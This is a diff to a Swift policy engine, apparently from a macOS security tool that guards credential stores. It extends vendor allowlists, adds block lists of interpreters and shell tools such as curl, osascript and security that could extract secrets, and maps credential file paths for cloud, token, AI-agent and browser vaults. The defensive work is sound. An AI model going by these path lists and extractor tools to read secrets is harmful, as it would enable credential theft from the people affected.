+        // Google LLC (`google-cloud-sdk`) & Docker Desktop bundled `kubectl` (`9BNSXJN65R`)
         "gcloud": ["EQHXZ8M8AV"],
         "gsutil": ["EQHXZ8M8AV"],
         "bq": ["EQHXZ8M8AV"],
-        "kubectl": ["EQHXZ8M8AV"],
-        // Docker Inc.
+        "kubectl": ["EQHXZ8M8AV", "9BNSXJN65R"],
+        // Docker Inc. (`docker` & official CLI plugins / credential helpers)
         "docker": ["9BNSXJN65R"],
+        "docker-buildx": ["9BNSXJN65R"],
+        "docker-compose": ["9BNSXJN65R"],
+        "docker-credential-desktop": ["9BNSXJN65R"],
+        "docker-credential-osxkeychain": ["9BNSXJN65R"],
         // GitHub, Inc. (`gh`)
         "gh": ["VEKTX9H2N7"],
+        // AgileBits Inc. (`1Password CLI`)
+        "op": ["2BUA8C4S2C"],
         // GPGTools GmbH (`MacGPG2` / GPG Suite)
         "gpg": ["PKV8ZPD836"],
         "gpg2": ["PKV8ZPD836"],
@@ -1781,15 +2713,106 @@ public final class PolicyEngine: @unchecked Sendable {
         "keyboxd": ["PKV8ZPD836"],
         "pinentry-mac": ["PKV8ZPD836"],
         // HashiCorp, Inc. (`terraform`)
-        "terraform": ["D38WU7D763"]
+        "terraform": ["D38WU7D763"],
+        // Anthropic PBC (`claude`) & OpenAI (`codex`)
+        "claude": ["Q6L2SF6YDW"],
+        "codex": ["2DC432GLL2"]
     ]
 
-    public static func matchesVerifiedCLIVendorTeam(processName: String, teamID: String?) -> Bool {
+    private static let disallowedRenamedVendorRuntimeIdentifiers: Set<String> = [
+        "python", "python3", "pypy", "pwsh", "powershell", "node", "nodejs", "bun", "deno",
+        "ruby", "perl", "php", "bash", "zsh", "sh", "fish", "curl", "wget", "sqlite3",
+        "lldb", "lldb-rpc-server", "lldb-mcp", "security", "osascript", "cat", "cp", "mv",
+        "dd", "rsync", "tar", "zip", "ditto", "openssl", "base64", "jq", "yq", "swift", "clang"
+    ]
+
+    public static func matchesVerifiedCLIVendorTeam(
+        processName: String,
+        teamID: String?,
+        signingIdentifier: String? = nil
+    ) -> Bool {
+        let canonical = canonicalVersionedCLIToolName(processName).lowercased()
         guard let team = teamID, !team.isEmpty,
-              let allowedTeams = verifiedCLIVendorTeamsByExecutable[processName] else {
+              let allowedTeams = verifiedCLIVendorTeamsByExecutable[canonical],
+              allowedTeams.contains(team) else {
             return false
         }
-        return allowedTeams.contains(team)
+        if let rawSigID = signingIdentifier?.lowercased().trimmingCharacters(in: .whitespacesAndNewlines),
+           !rawSigID.isEmpty {
+            let sigTail = rawSigID.split(separator: ".").last.map(String.init) ?? rawSigID
+            if disallowedRenamedVendorRuntimeIdentifiers.contains(rawSigID)
+                || disallowedRenamedVendorRuntimeIdentifiers.contains(sigTail)
+                || rawSigID.hasPrefix("org.python.")
+                || rawSigID.hasPrefix("com.microsoft.powershell")
+                || rawSigID.hasPrefix("org.nodejs.") {
+                return false
+            }
+        }
+        return true
+    }
+
+    private static func isUntrustedStagingBundleLocation(_ execPath: String, homeDirectory: String) -> Bool {
+        guard !execPath.isEmpty else { return false }
+        let normHome = normalizePath(homeDirectory, homeDirectory: homeDirectory)
+        let homeInTmp = normHome.hasPrefix("/tmp/")
+            || normHome.hasPrefix("/private/tmp/")
+            || normHome.hasPrefix("/var/tmp/")
+            || normHome.hasPrefix("/private/var/tmp/")
+        let normExec = normalizePath(execPath, homeDirectory: normHome)
+        if normExec.hasPrefix("\(normHome)/Downloads/") {
+            return true
+        }
+        if !homeInTmp,
+           (normExec.hasPrefix("/tmp/")
+            || normExec.hasPrefix("/private/tmp/")
+            || normExec.hasPrefix("/var/tmp/")
+            || normExec.hasPrefix("/private/var/tmp/")) {
+            return true
+        }
+        return false
+    }
+
+    private static func isBunPackageManagerSubcommand(_ arguments: [String]) -> Bool {
+        let allowedSubcommands: Set<String> = [
+            "install", "i", "add", "a", "remove", "rm", "update", "publish",
+            "pm", "outdated", "info", "link", "unlink", "audit", "patch"
+        ]
+        var idx = 1
+        while idx < arguments.count {
+            let tok = arguments[idx]
+            if tok == "--" { return false }
+            if tok == "-e" || tok == "--eval" || tok == "-p" || tok == "--print"
+                || tok.hasPrefix("-e") || tok.hasPrefix("--eval=") || tok.hasPrefix("--print=") {
+                return false
+            }
+            if tok == "--cwd" || tok == "-c" || tok == "--config" || tok == "--backend" || tok == "--registry" {
+                idx += 2
+                continue
+            }
+            if tok.hasPrefix("-") {
+                idx += 1
+                continue
+            }
+            return allowedSubcommands.contains(tok.lowercased())
+        }
+        return false
+    }
+
+    private static func resolveScopedRuleCLITool(for actor: ProcessInfoRecord, in vault: ProtectedVault) -> String? {
+        let matcher = vault.ownerMatcher
+        if !actor.hasInjectionOrDebugAbuse,
+           let scripted = resolveInterpreterBackedCLITool(processName: actor.processName, arguments: actor.arguments),
+           matcher.allowedExecutableNames.contains(scripted.toolName) {
+            return scripted.toolName
+        }
+        let canon = canonicalVersionedCLIToolName(actor.processName)
+        if matcher.allowedExecutableNames.contains(canon) {
+            return canon
+        }
+        if matcher.allowedExecutableNames.contains(actor.processName) {
+            return actor.processName
+        }
+        return nil
     }
 
     private static let dangerousSecuritySubcommands: Set<String> = [
@@ -2186,6 +3209,12 @@ public final class PolicyEngine: @unchecked Sendable {
         return appleSystemPrefixes.contains { execPath.hasPrefix($0) }
     }
 
+    /// Multi-user build stores (`/nix/store/`, `/gnu/store/`) are owned by `root` on disk, yet any unprivileged local
+    /// user can build and materialize arbitrary binaries there via `nix-build` / `nix-daemon` without root credentials (`CWE-269`).
+    public static func isUserBuildableStorePath(_ execPath: String) -> Bool {
+        execPath.hasPrefix("/nix/store/") || execPath.hasPrefix("/gnu/store/")
+    }
+
     public static func isTrustedCLIInstallLocation(_ execPath: String, processName: String) -> Bool {
         guard !processName.isEmpty,
               !execPath.hasPrefix(dataVolumeRoot + "/"),
@@ -2317,8 +3346,30 @@ public final class PolicyEngine: @unchecked Sendable {
         homeDirectory: String
     ) -> Bool {
         let normPath = normalizePath(touchedPath, homeDirectory: homeDirectory)
+        let canonical = canonicalVersionedCLIToolName(processName).lowercased()
+        if vaultID == "shell.ssh" {
+            if canonical == "gpgconf" {
+                return ProcessInspector.isSSHAgentSocketPath(normPath, homeDirectory: homeDirectory)
+            }
+            return true
+        }
+        if vaultID == "shell.aws" {
+            switch canonical {
+            case "aws", "sam":
+                return normPath.contains("/.aws")
+                    || matchesScopedSubvault(normPath, relativePaths: ["~/.aws"], homeDirectory: homeDirectory)
+            case "terraform":
+                return normPath.contains("/.terraform")
+                    || matchesScopedSubvault(normPath, relativePaths: ["~/.terraform.d/credentials.tfrc.json"], homeDirectory: homeDirectory)
+            case "s3cmd":
+                return normPath.contains("/.s3cfg")
+                    || matchesScopedSubvault(normPath, relativePaths: ["~/.s3cfg"], homeDirectory: homeDirectory)
+            default:
+                return false
+            }
+        }
         if vaultID == "shell.cloudkube" {
-            switch processName {
+            switch canonical {
             case "kubectl", "helm", "k9s":
                 return normPath.contains("/.kube")
                     || matchesScopedSubvault(normPath, relativePaths: ["~/.kube"], homeDirectory: homeDirectory)
@@ -2330,19 +3381,19 @@ public final class PolicyEngine: @unchecked Sendable {
             }
         }
         if vaultID == "shell.tokens" {
-            switch processName {
-            case "npm", "pnpm", "yarn":
+            switch canonical {
+            case "npm", "pnpm", "yarn", "bun":
                 return normPath.hasSuffix("/.npmrc")
                     || matchesScopedSubvault(normPath, relativePaths: ["~/.npmrc"], homeDirectory: homeDirectory)
-            case "twine":
+            case "twine", "uv":
                 return normPath.hasSuffix("/.pypirc")
                     || matchesScopedSubvault(normPath, relativePaths: ["~/.pypirc"], homeDirectory: homeDirectory)
-            case "git", "git-credential-osxkeychain":
+            case "git", "git-remote-https", "git-remote-http", "git-credential-osxkeychain":
                 return normPath.hasSuffix("/.git-credentials")
                     || normPath.hasSuffix("/.netrc")
                     || normPath.hasPrefix("Git credential helper")
                     || matchesScopedSubvault(normPath, relativePaths: ["~/.git-credentials", "~/.netrc"], homeDirectory: homeDirectory)
-            case "docker":
+            case "docker", "docker-buildx", "docker-compose", "docker-credential-desktop", "docker-credential-osxkeychain":
                 return normPath.contains("/.docker/")
                     || normPath.hasSuffix("/.docker/config.json")
                     || matchesScopedSubvault(normPath, relativePaths: ["~/.docker/config.json"], homeDirectory: homeDirectory)
@@ -2351,7 +3402,7 @@ public final class PolicyEngine: @unchecked Sendable {
                     || matchesScopedSubvault(normPath, relativePaths: ["~/.config/gh/hosts.yml"], homeDirectory: homeDirectory)
             case "cargo":
                 return normPath.contains("/.cargo/credentials")
-                    || matchesScopedSubvault(normPath, relativePaths: ["~/.cargo/credentials.toml"], homeDirectory: homeDirectory)
+                    || matchesScopedSubvault(normPath, relativePaths: ["~/.cargo/credentials.toml", "~/.cargo/credentials"], homeDirectory: homeDirectory)
             case "gem", "bundle":
                 return normPath.contains("/.gem/credentials")
                     || matchesScopedSubvault(normPath, relativePaths: ["~/.gem/credentials"], homeDirectory: homeDirectory)
@@ -2368,8 +3419,50 @@ public final class PolicyEngine: @unchecked Sendable {
                 return false
             }
         }
+        if vaultID == "shell.ai_agents" {
+            switch canonical {
+            case "claude":
+                return normPath.contains("/.claude/")
+                    || matchesScopedSubvault(normPath, relativePaths: ["~/.claude/.credentials.json"], homeDirectory: homeDirectory)
+            case "codex":
+                return normPath.contains("/.codex/")
+                    || matchesScopedSubvault(normPath, relativePaths: ["~/.codex/auth.json"], homeDirectory: homeDirectory)
+            case "huggingface-cli", "hf":
+                return normPath.contains("/huggingface/")
+                    || matchesScopedSubvault(normPath, relativePaths: ["~/.cache/huggingface/token"], homeDirectory: homeDirectory)
+            default:
+                return false
+            }
+        }
+        if vaultID == "shell.cloud_clis" {
+            switch canonical {
+            case "op":
+                return normPath.contains("/.config/op")
+                    || matchesScopedSubvault(normPath, relativePaths: ["~/.config/op"], homeDirectory: homeDirectory)
+            case "fly", "flyctl":
+                return normPath.contains("/.fly/")
+                    || matchesScopedSubvault(normPath, relativePaths: ["~/.fly/config.yml"], homeDirectory: homeDirectory)
+            case "pulumi":
+                return normPath.contains("/.pulumi/")
+                    || matchesScopedSubvault(normPath, relativePaths: ["~/.pulumi/credentials.json"], homeDirectory: homeDirectory)
+            case "stripe":
+                return normPath.contains("/.config/stripe")
+                    || matchesScopedSubvault(normPath, relativePaths: ["~/.config/stripe"], homeDirectory: homeDirectory)
+            case "supabase":
+                return normPath.contains("/.config/supabase")
+                    || matchesScopedSubvault(normPath, relativePaths: ["~/.config/supabase"], homeDirectory: homeDirectory)
+            case "vercel":
+                return normPath.contains("/com.vercel.cli/")
+                    || matchesScopedSubvault(normPath, relativePaths: ["~/Library/Application Support/com.vercel.cli/auth.json"], homeDirectory: homeDirectory)
+            case "wrangler":
+                return normPath.contains("/.wrangler/")
+                    || matchesScopedSubvault(normPath, relativePaths: ["~/Library/Preferences/.wrangler/config/default.toml"], homeDirectory: homeDirectory)
+            default:
+                return false
+            }
+        }
         if vaultID == "shell.history" {
-            switch processName {
+            switch canonical {
             case "zsh":
                 return normPath.hasSuffix("/.zsh_history")
                     || normPath.contains("/.zsh_sessions")
@@ -2378,15 +3471,34 @@ public final class PolicyEngine: @unchecked Sendable {
                 return normPath.hasSuffix("/.bash_history")
                     || normPath.contains("/.bash_sessions")
                     || matchesScopedSubvault(normPath, relativePaths: ["~/.bash_history", "~/.bash_sessions"], homeDirectory: homeDirectory)
+            case "fish":
+                return normPath.hasSuffix("/fish_history")
+                    || matchesScopedSubvault(normPath, relativePaths: ["~/.local/share/fish/fish_history"], homeDirectory: homeDirectory)
             case "psql":
                 return normPath.hasSuffix("/.psql_history")
                     || matchesScopedSubvault(normPath, relativePaths: ["~/.psql_history"], homeDirectory: homeDirectory)
             case "mysql":
                 return normPath.hasSuffix("/.mysql_history")
                     || matchesScopedSubvault(normPath, relativePaths: ["~/.mysql_history"], homeDirectory: homeDirectory)
+            case "node":
+                return normPath.hasSuffix("/.node_repl_history")
+                    || matchesScopedSubvault(normPath, relativePaths: ["~/.node_repl_history"], homeDirectory: homeDirectory)
             default:
                 return false
             }
+        }
+        return true
+    }
+
+    /// Authorizes `node` on `~/.node_repl_history` strictly when running as an interactive bare REPL attached to a verified TTY.
+    private static func isInteractiveNodeREPLHistoryOwner(_ actor: ProcessInfoRecord) -> Bool {
+        guard actor.pid > 1,
+              actor.arguments.count == 1,
+              actor.supplyChainManager == nil,
+              !actor.hasInjectionOrDebugAbuse,
+              ProcessInterceptor.hasTrustedTerminalHost(pid: actor.pid),
+              ProcessInterceptor.hasInteractiveTerminal(pid: actor.pid) else {
+            return false
         }
         return true
     }
@@ -2408,7 +3520,7 @@ public final class PolicyEngine: @unchecked Sendable {
             return false
         }
 
-        guard ProcessInterceptor.hasTrustedTerminalHost(pid: actor.pid) else { return false }
+        guard ProcessInterceptor.hasTrustedTerminalOrAttachedMultiplexerHost(pid: actor.pid) else { return false }
         if ProcessInterceptor.hasInteractiveTerminal(pid: actor.pid) { return true }
         // Terminal can close a login shell's stdin before its final history flush.
         return actor.arguments.first?.hasPrefix("-") == true
@@ -2497,6 +3609,60 @@ public final class PolicyEngine: @unchecked Sendable {
             "/System/Volumes/Preboot/Cryptexes/OS/System/Library/PrivateFrameworks/Safari"
         ]
         return trustedPrefixes.contains { execPath.hasPrefix($0) }
+    }
+
+    private static let allowedSafariWebKitXPCBundleIDs: Set<String> = [
+        "com.apple.WebKit.Networking",
+        "com.apple.WebKit.WebContent",
+        "com.apple.WebKit.WebContent.CaptivePortal",
+        "com.apple.WebKit.WebContent.Development",
+        "com.apple.WebKit.GPU",
+        "com.apple.WebKit.Databases",
+        "com.apple.WebKit.PushAndBackground"
+    ]
+
+    private static func isVerifiedAppleSafariWebKitService(_ actor: ProcessInfoRecord) -> Bool {
+        let sig = actor.codeSignature
+        guard sig.isSigned, sig.isValid, sig.isApplePlatformBinary, !sig.isAdHoc,
+              !actor.hasInjectionOrDebugAbuse, actor.supplyChainManager == nil,
+              let bundleID = sig.bundleID,
+              allowedSafariWebKitXPCBundleIDs.contains(bundleID) else {
+            return false
+        }
+        let path = actor.executablePath
+        let sealedWebKitRoots = [
+            "/System/Library/Frameworks/WebKit.framework/",
+            "/System/Volumes/Preboot/Cryptexes/App/System/Library/Frameworks/WebKit.framework/",
+            "/System/Cryptexes/App/System/Library/Frameworks/WebKit.framework/",
+            "/System/Volumes/Preboot/Cryptexes/OS/System/Library/Frameworks/WebKit.framework/"
+        ]
+        guard sealedWebKitRoots.contains(where: { path.hasPrefix($0) }),
+              path.contains("/XPCServices/"),
+              path.contains(".xpc/Contents/MacOS/") else {
+            return false
+        }
+
+        func isSafariAncestor(_ anc: AncestorProcess) -> Bool {
+            let p = anc.executablePath
+            if p.hasPrefix("/Applications/Safari.app/")
+                || p.hasPrefix("/System/Volumes/Preboot/Cryptexes/App/System/Applications/Safari.app/")
+                || p.hasPrefix("/System/Cryptexes/App/System/Applications/Safari.app/")
+                || isAppleSafariCryptexOrFrameworkBinary(p) {
+                return true
+            }
+            if let bid = anc.bundleID,
+               (bid == "com.apple.Safari" || bid.hasPrefix("com.apple.Safari.")) {
+                return p.hasPrefix("/System/") || p.hasPrefix("/Applications/Safari.app/")
+            }
+            return false
+        }
+
+        if actor.ppid == 1 {
+            // `launchd`-spawned XPC service: ensure no non-Safari intermediate ancestor was recorded
+            return actor.ancestry.allSatisfy { $0.pid <= 1 || isSafariAncestor($0) }
+        }
+        // Direct child (`ppid > 1`): must descend from a verified Apple Safari host (never a shell, script, or third-party app)
+        return !actor.ancestry.isEmpty && actor.ancestry.contains(where: isSafariAncestor)
     }
 
     private static let verifiedKeychainAppVendorTeamIDs: Set<String> = {
@@ -2589,20 +3755,54 @@ public final class PolicyEngine: @unchecked Sendable {
             return false
         }
 
-        let lowerName = actor.processName.lowercased()
-        let forbiddenCLIExtractors: Set<String> = [
-            "security", "osascript", "python", "python3", "node", "ruby", "perl",
-            "curl", "sh", "bash", "zsh", "fish", "cat", "cp", "mv", "dd", "rsync",
-            "scp", "sftp", "ssh", "git", "sqlite3", "tar", "zip", "ditto", "base64",
-            "openssl", "xxd", "hexdump", "strings", "awk", "sed", "grep", "rg", "find",
-            "lldb", "lldb-rpc-server", "swift", "swiftc", "swift-frontend", "clang", "clang++",
-            "bun", "deno", "java", "php", "pwsh"
-        ]
-        if forbiddenCLIExtractors.contains(lowerName) {
+        // Exclude multi-tenant third-party extension/plugin runner hosts (`Code Helper (Plugin)`, `Cursor Helper (Plugin)`,
+        // `Windsurf Helper (Plugin)`, `Antigravity IDE Helper (Plugin)`) where untrusted marketplace extensions run in-process (`CWE-863`).
+        let lowerBundleID = bundleID.lowercased()
+        if lowerPath.contains("helper (plugin)")
+            || actor.processName.lowercased().contains("helper (plugin)")
+            || lowerBundleID.hasSuffix(".helper.plugin")
+            || lowerBundleID.contains(".extension-host")
+            || lowerBundleID.contains(".plugin-host") {
+            return false
+        }
+
+        if isForbiddenEmbeddedCLIExtractor(actor) {
             return false
         }
 
         return true
+    }
+
+    private static let forbiddenEmbeddedCLIExtractorSet: Set<String> = [
+        "security", "osascript", "python", "python3", "node", "ruby", "perl",
+        "curl", "sh", "bash", "zsh", "fish", "cat", "cp", "mv", "dd", "rsync",
+        "scp", "sftp", "ssh", "git", "sqlite3", "tar", "zip", "ditto", "base64",
+        "openssl", "xxd", "hexdump", "strings", "awk", "sed", "grep", "rg", "find",
+        "lldb", "lldb-rpc-server", "lldb-mcp", "swift", "swiftc", "swift-frontend", "clang", "clang++",
+        "bun", "deno", "java", "php", "pwsh"
+    ]
+
+    /// Checks `forbiddenEmbeddedCLIExtractorSet` against `processName`, executable basename, AND signed Mach-O
+    /// `kSecCodeInfoIdentifier` (`bundleID` and its last dot-component) so renaming e.g. signed `python3`, `sqlite3`,
+    /// `lldb`, or `security` inside a `.app/Contents/MacOS/` wrapper cannot evade detection (`CWE-863`).
+    private static func isForbiddenEmbeddedCLIExtractor(_ actor: ProcessInfoRecord) -> Bool {
+        if forbiddenEmbeddedCLIExtractorSet.contains(actor.processName.lowercased()) {
+            return true
+        }
+        let execBase = ProcessInspector.fastLastPathComponent(actor.executablePath).lowercased()
+        if forbiddenEmbeddedCLIExtractorSet.contains(execBase) {
+            return true
+        }
+        if let sigID = actor.codeSignature.bundleID?.lowercased(), !sigID.isEmpty {
+            if forbiddenEmbeddedCLIExtractorSet.contains(sigID) {
+                return true
+            }
+            if let tail = sigID.split(separator: ".").last.map(String.init),
+               forbiddenEmbeddedCLIExtractorSet.contains(tail) {
+                return true
+            }
+        }
+        return false
     }
 
     // Only recognized Chromium rendering cache entries at a profile root are
@@ -2758,21 +3958,97 @@ public final class PolicyEngine: @unchecked Sendable {
         return "temporary_candidate"
     }
 
-    private static func isXProtectDirectoryInspection(_ actor: ProcessInfoRecord, path: String, home: String) -> Bool {
+    private static let xProtectDiscreteCredentialFileExtensions: Set<String> = [
+        "sqlite", "sqlite3", "db", "wal", "shm", "json",
+        "keychain", "keychain-db", "binarycookies",
+        "pem", "key", "p12", "pfx", "dmp"
+    ]
+
+    private static let xProtectDiscreteCredentialFileNames: Set<String> = [
+        "login data", "web data", "logins.json", "key4.db", "key3.db", "cert9.db"
+    ]
+
+    /// Authorizes read-only directory traversal (`O_RDONLY` on `S_IFDIR`, verified by `FileAccessMonitor`) performed by
+    /// Apple's SIP-protected `XProtectRemediator*` malware/adware plugins inside built-in `~/Library/` application vaults.
+    /// Regular file opens (`open file observed`), shell/SSH keys, canaries, workspaces, custom vaults, direct invocations
+    /// outside `XProtectPluginService`, and non-UUID CLI arguments remain strictly subject to vault holds.
+    private static func isXProtectDirectoryInspection(
+        _ actor: ProcessInfoRecord,
+        vault: ProtectedVault,
+        path: String,
+        home: String
+    ) -> Bool {
+        guard vault.permitsSystemMetadataIndexing,
+              vault.id != "pm.thieftblock",
+              (vault.category == .browser
+                || vault.category == .mailClient
+                || vault.category == .passwordManager
+                || (vault.category == .custom && vault.allowsSystemMetadataIndexing == true)) else {
+            return false
+        }
+
         let root = "/Library/Apple/System/Library/CoreServices/XProtect.app/Contents/"
+        let execPrefix = root + "MacOS/XProtectRemediator"
         let sig = actor.codeSignature
-        guard actor.executablePath == root + "MacOS/XProtectRemediatorPirrit",
+        guard actor.executablePath.hasPrefix(execPrefix) else { return false }
+        let pluginName = String(actor.executablePath.dropFirst(execPrefix.count))
+        guard !pluginName.isEmpty,
+              pluginName.allSatisfy({ $0.isASCII && ($0.isLetter || $0.isNumber) }),
+              actor.processName == "XProtectRemediator" + pluginName,
               sig.isSigned, sig.isValid, sig.isApplePlatformBinary, !sig.isAdHoc,
-              sig.bundleID == "com.apple.XProtectFramework.plugins.Pirrit",
-              actor.uid == getuid(), actor.supplyChainManager == nil,
+              sig.bundleID == "com.apple.XProtectFramework.plugins." + pluginName,
+              actor.uid == getuid(), actor.supplyChainManager == nil, !actor.hasInjectionOrDebugAbuse,
               actor.ppid > 1, let parent = actor.ancestry.last, parent.pid == actor.ppid,
-              parent.executablePath == root + "XPCServices/XProtectPluginService.xpc/Contents/MacOS/XProtectPluginService",
-              home.hasPrefix("/") else { return false }
-        let profiles = home + "/Library/Application Support/Firefox/Profiles/"
-        guard path.hasPrefix(profiles) else { return false }
-        let parts = path.dropFirst(profiles.count).split(separator: "/", omittingEmptySubsequences: false)
-        guard let profile = parts.first, !profile.isEmpty, profile != ".", profile != ".." else { return false }
-        return parts.count == 1 || (parts.count == 3 && parts[1] == "weave" && parts[2] == "logs")
+              parent.executablePath == root + "XPCServices/XProtectPluginService.xpc/Contents/MacOS/XProtectPluginService" else {
+            return false
+        }
+        if let parentStart = parent.startTimeMicroseconds, parentStart > 0,
+           let childStart = actor.startTimeMicroseconds, childStart > 0,
+           parentStart > childStart {
+            return false
+        }
+        if !actor.arguments.isEmpty {
+            guard actor.arguments.count <= 2,
+                  actor.arguments[0] == actor.executablePath else {
+                return false
+            }
+            if actor.arguments.count == 2, UUID(uuidString: actor.arguments[1]) == nil {
+                return false
+            }
+        }
+
+        guard home.hasPrefix("/") else { return false }
+        let normalizedHome = home.count > 1 && home.hasSuffix("/") ? String(home.dropLast()) : home
+        let libraryPrefix = normalizedHome + "/Library/"
+        let relative: Substring
+        if path.hasPrefix(libraryPrefix) {
+            relative = path.dropFirst(libraryPrefix.count)
+        } else if vault.category == .custom, vault.allowsSystemMetadataIndexing == true {
+            let normPath = normalizePath(path, homeDirectory: normalizedHome)
+            let prefixes = effectiveVaultPrefixes(for: vault, homeDirectory: normalizedHome)
+            guard let matchedPrefix = prefixes.first(where: { pathMatchesVaultPrefix(normPath, vaultPrefix: $0) }) else {
+                return false
+            }
+            let tail = normPath.dropFirst(matchedPrefix.count)
+            relative = tail.isEmpty ? Substring((normPath as NSString).lastPathComponent) : tail.dropFirst(tail.first == "/" ? 1 : 0)
+        } else {
+            return false
+        }
+
+        let parts = relative.split(separator: "/", omittingEmptySubsequences: false)
+        guard !parts.isEmpty,
+              parts.allSatisfy({ !$0.isEmpty && $0 != "." && $0 != ".." }) else {
+            return false
+        }
+        let leafLower = parts.last!.lowercased()
+        if xProtectDiscreteCredentialFileNames.contains(leafLower) {
+            return false
+        }
+        let ext = (leafLower as NSString).pathExtension
+        if !ext.isEmpty && xProtectDiscreteCredentialFileExtensions.contains(ext) {
+            return false
+        }
+        return true
     }
 
     private static let safariHelperID = "com.apple.SafariPlatformSupport.Helper"
